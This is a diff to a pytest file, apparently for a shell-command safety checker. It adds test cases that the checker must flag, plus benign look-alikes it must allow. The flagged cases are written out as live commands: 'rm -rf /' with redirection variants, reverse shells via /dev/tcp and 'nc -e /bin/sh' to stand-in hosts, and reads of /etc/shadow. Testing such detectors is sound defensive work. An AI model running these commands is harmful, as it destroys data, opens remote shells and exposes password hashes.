@@ -5,6 +5,9 @@ import pytest
     "command",
     [
         "rm -rf /",
+        "rm -rf 2>&1 /",
+        "rm -rf /&>log",
+        "rm -rf >|log /",
         "rm -rf ~",
         "rm -rf *",
         "rm -fr $HOME",
@@ -78,6 +81,7 @@ def test_quote_aware_shell_split():
         "echo ping >/dev/udp/example.test/123",
         'echo ping > "/dev/tcp/example.test/123"',
         "echo ping > '/dev/tcp/example.test/123'",
+        "cat < '/dev/tcp/example.test/123'",
         "nc -e /bin/sh 10.0.0.1 4444",
         "env /usr/bin/ncat example.test 123 -c bash",
         "echo ok && netcat -e '/bin/dash' example.test 123",
@@ -139,6 +143,9 @@ def test_sensitive_system_file_commands(binary):
         """python3 -c "print(open('/etc/shadow').read())" """,
         "echo $(cat /etc/shadow)",
         "echo ok && cat </etc/shadow",
+        "cat 2>&1 /etc/shadow",
+        "cat</etc/shadow",
+        r"echo \>& cat /etc/shadow",
     ],
 )
 def test_sensitive_paths_in_arguments(command):
@@ -159,6 +166,9 @@ def test_sensitive_paths_in_arguments(command):
         "pytest tests/test_ssh.py",
         "echo '/dev/tcp/example.test/123'",
         "echo 'nc -e /bin/sh example.test 123'",
+        "echo nc -e /bin/sh",
+        "cat <<< '/dev/tcp/example.test/123'",
+        "cat < /dev/sda",
         "nc -e /bin/show example.test 123",
         "cat notes && echo /etc/shadow",
         "nc example.test 123 && echo -e /bin/sh",
